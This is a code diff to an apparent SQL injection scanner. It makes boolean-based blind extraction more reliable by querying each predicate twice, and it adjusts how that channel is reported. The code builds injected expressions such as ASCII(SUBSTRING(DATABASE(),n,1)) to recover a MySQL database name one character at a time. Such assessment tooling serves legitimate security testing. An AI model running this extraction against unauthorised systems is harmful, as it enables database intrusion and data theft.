@@ -890,25 +890,28 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             boolean_predicate_result("1=2", 3),
             boolean_predicate_result("1=2", 4),
         ]
+        def predicate_twice(predicate: str, counter: list[int]) -> bool | None:
+            first = boolean_predicate_result(predicate, counter[0] + 1)
+            second = boolean_predicate_result(predicate, counter[0] + 2)
+            counter[0] += 2
+            return first if first is not None and first == second else None
+
         request_counter = [4]
         length = (
             recover_integer("LENGTH(DATABASE())", 0, 64, request_counter)
             if oracle_controls == [True, True, False, False] else None
         )
         length_over_limit = (
-            boolean_predicate_result("LENGTH(DATABASE())>64", request_counter[0] + 1)
+            predicate_twice("LENGTH(DATABASE())>64", request_counter)
             if length == 64 else False
         )
-        request_counter[0] += 1 if length == 64 else 0
         recovered = []
-        if length is not None and not length_over_limit:
+        if length is not None and length_over_limit is False:
             for position in range(1, length + 1):
                 expression = f"ASCII(SUBSTRING(DATABASE(),{position},1))"
                 codepoint = recover_integer(expression, 32, 126, request_counter)
-                below_ascii = boolean_predicate_result(f"{expression}<32", request_counter[0] + 1)
-                request_counter[0] += 1
-                above_ascii = boolean_predicate_result(f"{expression}>126", request_counter[0] + 1)
-                request_counter[0] += 1
+                below_ascii = predicate_twice(f"{expression}<32", request_counter)
+                above_ascii = predicate_twice(f"{expression}>126", request_counter)
                 if codepoint is None or below_ascii is not False or above_ascii is not False:
                     recovered = []
                     break
@@ -935,9 +938,9 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             "Boolean-based metadata extraction is currently implemented only for the MySQL profile."
         )
 
-    # Hard invariant: this assessment currently has a UNION-only metadata
-    # extractor. Never report enumeration as attempted when no UNION shape was
-    # established, even if another SQLi technique was confirmed.
+    # Keep metadata-channel results separate: Boolean fallback can currently
+    # recover only the current database identifier; schema/table/column
+    # enumeration still requires a verified UNION result shape.
     if union_column_count is None and not enumeration_confirmed:
         enumeration_attempted = boolean_extraction_attempted
         enumeration_confirmed = False
@@ -1035,8 +1038,8 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         ),
         channel_assessment(
             "boolean",
-            tested=boolean_extraction_attempted,
-            supported=True,
+            tested=boolean_confirmed_pair is not None,
+            supported=vendor == "mysql",
             verification_passed=boolean_database_name is not None,
             independent_result=boolean_database_name is not None,
             valid_result_count=int(boolean_database_name is not None),
